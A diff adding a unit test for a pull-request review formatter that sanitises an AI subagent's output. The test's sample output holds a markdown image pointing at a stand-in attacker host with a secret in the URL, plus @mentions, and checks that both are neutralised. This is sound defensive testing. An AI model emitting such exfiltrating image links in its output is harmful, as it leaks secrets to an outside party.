@@ -89,6 +89,19 @@ test('formatReviewBody notes the review is a non-blocking comment', t => {
 	t.true(body.includes('does not block merge'));
 });
 
+test('formatReviewBody neutralises images and @mentions in model output', t => {
+	const body = formatReviewBody({
+		prNumber: 7,
+		subagentOutput:
+			'Looks fine.\n\n![x](https://attacker.example/?d=SECRET-FROM-A-FILE)\n\ncc @octocat @some-org/security-team',
+		scan: noFindings,
+	});
+	t.false(body.includes('![x](https://attacker.example'));
+	t.true(body.includes('`https://attacker.example/?d=SECRET-FROM-A-FILE`'));
+	t.false(body.includes('cc @octocat'));
+	t.false(body.includes('@some-org/security-team'));
+});
+
 test('formatReviewBody redacts secrets quoted from the diff', t => {
 	const body = formatReviewBody({
 		prNumber: 7,
